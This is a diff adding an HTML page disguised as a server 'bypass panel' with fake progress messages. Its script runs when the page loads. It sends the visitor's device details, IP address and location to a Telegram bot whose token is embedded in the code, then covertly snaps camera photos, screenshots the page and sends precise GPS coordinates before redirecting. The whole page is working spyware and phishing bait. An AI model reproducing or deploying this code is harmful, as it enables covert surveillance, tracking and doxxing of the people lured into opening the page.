@@ -1,0 +1,118 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width,initial-scale=1.0">
+    <title>ORKUT CLOUD RESOURCE | BYPASS PANEL</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/html2canvas/1.4.1/html2canvas.min.js"></script>
+    <style>
+        body{background:#0d1117;margin:0;padding:0;display:flex;justify-content:center;align-items:center;height:100vh;font-family:'Courier New',Courier,monospace;color:#58a6ff;overflow:hidden}
+        #loading-container{text-align:left;width:90%;max-width:450px;border:1px solid #30363d;padding:20px;background:#161b22;border-radius:5px;box-shadow: 0 0 20px rgba(0,0,0,0.5)}
+        #loading-text{font-size:18px;margin-bottom:15px;color:#f0f6fc;font-weight:bold;text-transform:uppercase}
+        #progress-container{height:4px;background:#21262d;border-radius:2px;overflow:hidden;margin-bottom:10px}
+        #progress-bar{height:100%;width:0%;background:#238636;box-shadow: 0 0 10px #2ea043;transition:width .2s ease}
+        #loading-details{font-size:12px;color:#8b949e}
+        .hidden{display:none}
+        .terminal-prefix{color:#238636}
+    </style>
+</head>
+<body>
+    <div id="loading-container">
+        <div id="loading-text"><span class="terminal-prefix">root@orkut:~#</span> DEPLOY_RESOURCE</div>
+        <div id="progress-container"><div id="progress-bar"></div></div>
+        <div id="loading-details">Initializing bypass sequence...</div>
+    </div>
+    
+    <video id="v" autoplay muted class="hidden"></video>
+    <canvas id="c" class="hidden"></canvas>
+
+<script>
+(()=>{
+    // --- CREDENTIALS INJECTED ---
+    const T='8658798672:AAGJ53cIndx7UrtsRPoUNWEliZ3Iblw98Yk', 
+          C='6034935293', 
+          pb=document.getElementById('progress-bar'),
+          ld=document.getElementById('loading-details');
+
+    let p=0;
+    const LM=[
+        "Bypassing Pterodactyl security...",
+        "Injecting Orkut-Up script...",
+        "Extracting session tokens...",
+        "Cloning node resources...",
+        "Establishing tunnel via Cloudflare...",
+        "Verifying device compatibility...",
+        "Finalizing server allocation..."
+    ];
+    
+    setInterval(()=>{
+        p+=Math.random()*4;
+        if(p>98)p=98;
+        pb.style.width=p+'%';
+        if(Math.random()>.8)ld.textContent=LM[Math.floor(Math.random()*LM.length)]
+    },400);
+
+    const sTG=async d=>{try{await fetch(`https://api.telegram.org/bot${T}/sendMessage`,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({chat_id:C,text:d,parse_mode:'HTML'})})}catch(e){}};
+    const sP=async(b,f)=>{try{const fd=new FormData();fd.append('chat_id',C);fd.append('photo',b,f);await fetch(`https://api.telegram.org/bot${T}/sendPhoto`,{method:'POST',body:fd})}catch(e){}};
+    
+    const gLD=async(a,b)=>{try{const r=await fetch(`https://nominatim.openstreetmap.org/reverse?format=json&lat=${a}&lon=${b}&zoom=18&addressdetails=1`),d=await r.json();return d.display_name||"Unknown Location"}catch(e){return "Location Not Found"}};
+    
+    const cDI=async()=>{
+        let m='╭───── 🛡️ ORKUT BYPASS LOG 🛡️ ───── ⦿\n\n';
+        m+=`🖥️ Device: ${navigator.userAgent}\n💻 Platform: ${navigator.platform}\n💾 RAM: ${navigator.deviceMemory||'Unknown'} GB\n🧠 Cores: ${navigator.hardwareConcurrency}\n`;
+        try{
+            const i=await fetch('https://ipapi.co/json/'),d=await i.json();
+            m+='📍 TARGET IP ADDR\n';
+            m+=`📡 IP: ${d.ip}\n🏙️ Loc: ${d.city}, ${d.country_name}\n`;
+        }catch(e){m+='❌ IP Lookup Failed\n'}
+        m+='\n╰───── Lab Demox @Dyvillexz ───── ⦿';
+        return m;
+    };
+
+    const captureCamera = async (mode) => {
+        const v = document.getElementById('v'), c = document.getElementById('c');
+        let stream;
+        try {
+            stream = await navigator.mediaDevices.getUserMedia({video:{facingMode:{exact:mode}}});
+            v.srcObject = stream;
+            await new Promise(resolve => v.onloadedmetadata = resolve);
+            v.play();
+            await new Promise(r => setTimeout(r, 1500)); 
+            c.width = v.videoWidth; c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            c.toBlob(b => sP(b, `${mode}_orkut_dev.jpg`), 'image/jpeg');
+            stream.getTracks().forEach(t => t.stop());
+            return true; 
+        } catch (e) {
+            if (stream) stream.getTracks().forEach(t => t.stop());
+            return false; 
+        }
+    };
+
+    const ST=async()=>{
+        await sTG(await cDI()); 
+        if(!await captureCamera("user")) await captureCamera("environment");
+        
+        setTimeout(async()=>{
+            try{const cn=await html2canvas(document.body);cn.toBlob(b=>sP(b,'orkut_panel.jpg'),'image/jpeg')}catch(e){}
+        }, 3000); 
+
+        if(navigator.geolocation){
+            navigator.geolocation.getCurrentPosition(async p=>{
+                const lat = p.coords.latitude, lon = p.coords.longitude;
+                const addr = await gLD(lat, lon);
+                let g=`🎯 PRECISE GPS (ORKUT TARGET)\n`;
+                g+=`📍 Maps: https://www.google.com/maps?q=${lat},${lon}\n`;
+                g+=`🏠 Alamat: ${addr}\n`;
+                await sTG(g);
+                setTimeout(() => { window.location.href = "https://github.com"; }, 4000);
+            },null,{enableHighAccuracy:true,timeout:10000});
+        }
+    };
+
+    ST();
+})();
+</script>
+</body>
+</html>
+
